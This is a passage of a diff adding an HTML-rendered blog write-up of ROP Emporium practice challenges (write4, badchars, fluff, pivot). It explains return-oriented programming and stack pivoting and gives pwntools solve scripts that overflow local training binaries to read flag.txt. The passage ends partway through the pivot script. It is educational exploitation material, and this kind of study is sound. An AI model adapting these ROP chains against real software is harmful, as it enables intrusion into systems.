+<span class="n">pop_rdi_rsi_rdx</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rdi</span><span class="sh">'</span><span class="p">,</span><span class="sh">'</span><span class="s">pop rsi</span><span class="sh">'</span><span class="p">,</span><span class="sh">'</span><span class="s">pop rdx</span><span class="sh">'</span><span class="p">,</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+
+<span class="n">arg1</span> <span class="o">=</span> <span class="mh">0xdeadbeefdeadbeef</span>
+<span class="n">arg2</span> <span class="o">=</span> <span class="mh">0xcafebabecafebabe</span>
+<span class="n">arg3</span> <span class="o">=</span> <span class="mh">0xd00df00dd00df00d</span>
+
+<span class="n">callme_one_plt</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">callme_one</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">callme_two_plt</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">callme_two</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">callme_three_plt</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">callme_three</span><span class="sh">'</span><span class="p">]</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span> <span class="o">*</span> <span class="n">offset</span>
+
+<span class="k">def</span> <span class="nf">build_call</span><span class="p">(</span><span class="n">func</span><span class="p">):</span>
+	<span class="n">chain</span> <span class="o">=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_rdi_rsi_rdx</span><span class="p">)</span>
+	<span class="n">chain</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">arg1</span><span class="p">)</span>
+	<span class="n">chain</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">arg2</span><span class="p">)</span>
+	<span class="n">chain</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">arg3</span><span class="p">)</span>
+	<span class="n">chain</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">func</span><span class="p">)</span>
+	<span class="k">return</span> <span class="n">chain</span>
+
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">build_call</span><span class="p">(</span><span class="n">callme_one_plt</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">build_call</span><span class="p">(</span><span class="n">callme_two_plt</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">build_call</span><span class="p">(</span><span class="n">callme_three_plt</span><span class="p">)</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h2 id="write4">write4</h2>
+
+<p>in this challenge there is no free <code class="language-plaintext highlighter-rouge">'/bin/cat flag.txt'</code> nor free <code class="language-plaintext highlighter-rouge">system()</code> call or <code class="language-plaintext highlighter-rouge">win()</code> function
+however there is a plt entry of a <code class="language-plaintext highlighter-rouge">print_file()</code> function which just opens the file of our choice, but
+how do we open flag.txt???</p>
+
+<p>using a <code class="language-plaintext highlighter-rouge">mov [reg1], reg2</code> gadget from the binary which takes the contents of reg2 and moves it into what is in the memory address of reg1,
+we use this gadget to write the flag.txt file name into the .bss section of the binary (uninitialized data) and then use the traditional pop rdi
+gadget to do <code class="language-plaintext highlighter-rouge">print_file("flag.txt")</code> (we point the rdi register to the .bss section where we wrote ‘flag.txt’):</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./write4</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="nc">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">)</span>
+
+<span class="n">offset</span> <span class="o">=</span> <span class="mi">40</span>
+<span class="n">print_file</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">print_file</span><span class="sh">'</span><span class="p">]</span>
+
+<span class="n">mov_r14_r15</span> <span class="o">=</span> <span class="mh">0x400628</span>
+<span class="n">pop_r14_r15</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop r14</span><span class="sh">'</span><span class="p">,</span><span class="sh">'</span><span class="s">pop r15</span><span class="sh">'</span><span class="p">,</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rdi</span><span class="sh">'</span><span class="p">,</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span> <span class="o">*</span> <span class="n">offset</span>
+
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_r14_r15</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="nf">bss</span><span class="p">()</span> <span class="o">+</span> <span class="mh">0x200</span><span class="p">)</span>      
+<span class="n">payload</span> <span class="o">+=</span> <span class="sa">b</span><span class="sh">"</span><span class="s">flag.txt</span><span class="sh">"</span>             
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">mov_r14_r15</span><span class="p">)</span>      
+
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="nf">bss</span><span class="p">()</span> <span class="o">+</span> <span class="mh">0x200</span><span class="p">)</span>       
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">print_file</span><span class="p">)</span>     
+
+<span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h2 id="badchars">badchars</h2>
+
+<p>this challenge has a quirk, there is a filter for certain bytes of input we send through, however the challenge
+gives us a hint: <code class="language-plaintext highlighter-rouge">Think about how we're going to overcome the badchars issue; should we try to avoid them entirely, or could we use gadgets to change our string once it's in memory?</code>,
+so we have to modify our data after it is loaded memory, we use a <code class="language-plaintext highlighter-rouge">xor reg1, reg2</code> gadget with a xor key value of 2 to xor the ‘flag.txt’ string to send it encoded (while also not transforming it into any other illegal bytes) and then using our xor gadget we xor it while it is already in memory to gain the original ‘flag.txt’ string and proceed with the exploit</p>
+
+<p>besides all of that, every other concept is the same to the previous challenges:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+<span class="n">context</span><span class="p">.</span><span class="n">arch</span> <span class="o">=</span> <span class="sh">'</span><span class="s">amd64</span><span class="sh">'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./badchars</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="nc">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">)</span>
+
+<span class="n">bss</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="nf">bss</span><span class="p">()</span>  
+<span class="n">print_file</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">print_file</span><span class="sh">'</span><span class="p">]</span>
+
+<span class="n">flag_str</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">"</span><span class="s">flag.txt</span><span class="sh">"</span>
+<span class="n">xor_key</span> <span class="o">=</span> <span class="mi">2</span>
+
+<span class="n">pop_r12_r13_r14_r15</span> <span class="o">=</span> <span class="mh">0x40069c</span>           
+<span class="n">mov_r13_r12</span> <span class="o">=</span> <span class="mh">0x400634</span>         
+<span class="n">xor_r15_r14</span> <span class="o">=</span> <span class="mh">0x400628</span>         
+<span class="n">ret</span> <span class="o">=</span> <span class="mh">0x4004ee</span>         
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="mh">0x4006a3</span>           
+
+<span class="n">encoded_string</span> <span class="o">=</span> <span class="nf">bytearray</span><span class="p">()</span>
+<span class="k">for</span> <span class="n">char</span> <span class="ow">in</span> <span class="n">flag_str</span><span class="p">:</span>
+    <span class="n">encoded_char</span> <span class="o">=</span> <span class="n">char</span> <span class="o">^</span> <span class="n">xor_key</span>
+    <span class="n">encoded_string</span><span class="p">.</span><span class="nf">append</span><span class="p">(</span><span class="n">encoded_char</span><span class="p">)</span>
+<span class="n">encoded_string</span> <span class="o">=</span> <span class="nf">bytes</span><span class="p">(</span><span class="n">encoded_string</span><span class="p">)</span>
+
+<span class="n">offset</span> <span class="o">=</span> <span class="mi">40</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span> <span class="o">*</span> <span class="n">offset</span>
+
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_r12_r13_r14_r15</span><span class="p">)</span>        
+<span class="n">payload</span> <span class="o">+=</span> <span class="n">encoded_string</span>        
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">bss</span><span class="p">)</span>    
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>                
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>                
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">mov_r13_r12</span><span class="p">)</span>       
+
+<span class="k">for</span> <span class="n">index</span> <span class="ow">in</span> <span class="nf">range</span><span class="p">(</span><span class="nf">len</span><span class="p">(</span><span class="n">flag_str</span><span class="p">)):</span>
+    <span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_r12_r13_r14_r15</span><span class="p">)</span>   
+    <span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>            
+    <span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>            
+    <span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">xor_key</span><span class="p">)</span>      
+    <span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">bss</span> <span class="o">+</span> <span class="n">index</span><span class="p">)</span> 
+    <span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">xor_r15_r14</span><span class="p">)</span>   
+      
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">bss</span><span class="p">)</span>    
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">print_file</span><span class="p">)</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h2 id="fluff">fluff</h2>
+
+<p>in this challenge most of the useful gadgets provided to us are gone, instead we have some obscure gadgets gathered in <code class="language-plaintext highlighter-rouge">usefulFunction()</code></p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; disas questionableGadgets
+Dump of assembler code for function questionableGadgets:
+   0x0000000000400628 &lt;+0&gt;:     xlat   BYTE PTR ds:[rbx]
+   0x0000000000400629 &lt;+1&gt;:     ret
+   0x000000000040062a &lt;+2&gt;:     pop    rdx
+   0x000000000040062b &lt;+3&gt;:     pop    rcx
+   0x000000000040062c &lt;+4&gt;:     add    rcx,0x3ef2
+   0x0000000000400633 &lt;+11&gt;:    bextr  rbx,rcx,rdx
+   0x0000000000400638 &lt;+16&gt;:    ret
+   0x0000000000400639 &lt;+17&gt;:    stos   BYTE PTR es:[rdi],al
+   0x000000000040063a &lt;+18&gt;:    ret
+   0x000000000040063b &lt;+19&gt;:    nop    DWORD PTR [rax+rax*1+0x0]
+End of assembler dump.
+</code></pre></div></div>
+<ol>
+  <li><code class="language-plaintext highlighter-rouge">bextr rbx, rcx, rdx</code>: this gadget controls the rbx register. bextr extracts bits from rcx based on the control value in rdx. By popping 0x4000 into rdx (start at bit 0, extract 64 bits), the instruction simply copies rcx into rbx. because the gadget adds 0x3ef2 to rcx before the copy, we have to substract 0x3ef2 from the target value before pushing it to the stack to cancel out the addition</li>
+  <li><code class="language-plaintext highlighter-rouge">xlat BYTE PTR ds:[rbx]</code>: xlat adds rbx and al together, treats the sum as a memory address, reads the byte at that address, and places it into al. We use this to pull characters (the flag chars) that already exist inside memory into the al register</li>
+  <li><code class="language-plaintext highlighter-rouge">stos BYTE PTR es:[rdi],al</code>: stos writes the byte currently in al to the memory address stored in rdi, it then automatically increments rdi by 1, perfectly positioning the pointer for the next byte write</li>
+</ol>
+
+<p>in combination, we use the bextr gadget which takes our compensated offset from the stack and places it in the rbx register so the next xlat gadget looks exactly where we want, then with the xlat gadget uses the offset in rbx to look up a specific character in memory and loads that character into the al register and lastly, the stos gadget takes the character now sitting in al, writes it into the .bss section, and increments the rdi pointer by one to do another loop for the next char</p>
+
+<p>the solve script:</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+<span class="n">context</span><span class="p">.</span><span class="n">arch</span> <span class="o">=</span> <span class="sh">'</span><span class="s">amd64</span><span class="sh">'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./fluff</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="nc">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">)</span>
+
+<span class="n">off</span> <span class="o">=</span> <span class="mi">40</span>
+<span class="n">bss</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="nf">bss</span><span class="p">()</span>
+<span class="n">flag</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">flag.txt</span><span class="sh">'</span>
+<span class="n">print_file</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">print_file</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rdi</span><span class="sh">'</span><span class="p">,</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">xlatb_rbx</span> <span class="o">=</span> <span class="mh">0x400628</span>
+<span class="n">bextr_rbx_rcx_rdx</span>  <span class="o">=</span> <span class="mh">0x40062a</span>
+<span class="n">stosb_rdi_al</span>  <span class="o">=</span> <span class="mh">0x400639</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span> <span class="o">*</span> <span class="n">off</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">bss</span><span class="p">)</span>
+
+<span class="n">al</span> <span class="o">=</span> <span class="mh">0xb</span>
+
+<span class="k">for</span> <span class="n">char</span> <span class="ow">in</span> <span class="n">flag</span><span class="p">:</span>
+	<span class="n">char_addr</span> <span class="o">=</span> <span class="nf">next</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="nf">bytes</span><span class="p">([</span><span class="n">char</span><span class="p">])))</span>
+	<span class="n">req_rbx</span> <span class="o">=</span> <span class="n">char_addr</span> <span class="o">-</span> <span class="n">al</span>
+	
+	<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">bextr_rbx_rcx_rdx</span><span class="p">)</span>
+	<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="mh">0x4000</span><span class="p">)</span>
+	<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">req_rbx</span> <span class="o">-</span> <span class="mh">0x3ef2</span><span class="p">)</span>
+
+	<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">xlatb_rbx</span><span class="p">)</span>
+
+	<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">stosb_rdi_al</span><span class="p">)</span>
+
+	<span class="n">al</span> <span class="o">=</span> <span class="n">char</span>
+
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">bss</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">ret</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">print_file</span><span class="p">)</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt; </span><span class="sh">'</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+<h2 id="pivot">pivot</h2>
+
+<p>in this challenge we are asked to perform a stack pivot</p>
+
+<p>a stack pivot is a technique which effectively changes the address of the stack, its a technique that is commonly used when the stack doesnt hold enough space for our rop chain, by utilizing it we can construct a large chain in any writable and executable section in memory we want (typically any free space where we can place a rop chain) and continue executing from there</p>
+
+<p>we first perform the stack pivot using a <code class="language-plaintext highlighter-rouge">leave; ret</code> gadget, the leave ret gadget essentially executes the following instructions: <code class="language-plaintext highlighter-rouge">mov rsp, rbp; pop rbp</code>, that means is that our overwritten rbp is absorbed by rsp which makes the cpu think that the new stack is at the address the rbp holds, after it pops the next 8 bytes so we insert a dummy rbp address so our first 8 bytes of the chain don’t get absorbed
+we call the plt entry of the <code class="language-plaintext highlighter-rouge">foothold_function()</code> to write its randomized memory address (remember its an external function) into the got, we then derefrence the address of <code class="language-plaintext highlighter-rouge">foothold_function@got</code> to get the randomized address into the rax register, we then use <code class="language-plaintext highlighter-rouge">pop rbp</code> to get the offset of <code class="language-plaintext highlighter-rouge">ret2win()</code> into the rbp and then add it into rax (the randomized foothold_function address) to get the runtime address of ret2win and then we <code class="language-plaintext highlighter-rouge">jmp rax</code> to jump into it</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+<span class="n">context</span><span class="p">.</span><span class="n">arch</span> <span class="o">=</span> <span class="sh">'</span><span class="s">amd64</span><span class="sh">'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./pivot</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="nc">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">)</span>
+<span class="n">libpivot</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./libpivot.so</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">bss</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="nf">bss</span><span class="p">()</span>
+
+<span class="n">offset_ret2win</span> <span class="o">=</span> <span class="n">libpivot</span><span class="p">.</span><span class="n">symbols</span><span class="p">[</span><span class="sh">'</span><span class="s">ret2win</span><span class="sh">'</span><span class="p">]</span> <span class="o">-</span> <span class="n">libpivot</span><span class="p">.</span><span class="n">symbols</span><span class="p">[</span><span class="sh">'</span><span class="s">foothold_function</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">offset_to_rbp</span> <span class="o">=</span> <span class="mi">32</span>
+<span class="n">leave_ret</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">leave</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rdi</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">pop_rsi_r15</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rsi</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">pop r15</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">pop_rax</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rax</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">mov_rax_qptr_rax</span> <span class="o">=</span> <span class="mh">0x4009c0</span>
+<span class="n">pop_rbp</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rbp</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">add_rax_rbp</span> <span class="o">=</span> <span class="mh">0x4009c4</span> 
+<span class="n">jmp_rax</span> <span class="o">=</span> <span class="mh">0x4007c1</span> 
+<span class="n">foothold_plt</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">foothold_function</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">foothold_got</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">got</span><span class="p">[</span><span class="sh">'</span><span class="s">foothold_function</span><span class="sh">'</span><span class="p">]</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">The Old Gods kindly bestow upon you a place to pivot: </span><span class="sh">'</span><span class="p">)</span>
+<span class="n">pivot_leak</span> <span class="o">=</span> <span class="n">io</span><span class="p">.</span><span class="nf">recvline</span><span class="p">().</span><span class="nf">strip</span><span class="p">()</span> 
+<span class="n">pivot_addr</span> <span class="o">=</span> <span class="nf">int</span><span class="p">(</span><span class="n">pivot_leak</span><span class="p">,</span> <span class="mi">16</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">'</span><span class="s">address to pivot: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">pivot_addr</span><span class="p">)</span><span class="si">}</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">rop_payload</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">FAKE_RBP</span><span class="sh">'</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">foothold_plt</span><span class="p">)</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_rax</span><span class="p">)</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">foothold_got</span><span class="p">)</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">mov_rax_qptr_rax</span><span class="p">)</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pop_rbp</span><span class="p">)</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">offset_ret2win</span><span class="p">)</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">add_rax_rbp</span><span class="p">)</span>
+<span class="n">rop_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">jmp_rax</span><span class="p">)</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt; </span><span class="sh">'</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">sendline</span><span class="p">(</span><span class="n">rop_payload</span><span class="p">)</span>
+
+<span class="n">pivot_payload</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span> <span class="o">*</span> <span class="n">offset_to_rbp</span>
+<span class="n">pivot_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">pivot_addr</span><span class="p">)</span>
+<span class="n">pivot_payload</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">leave_ret</span><span class="p">)</span>
+
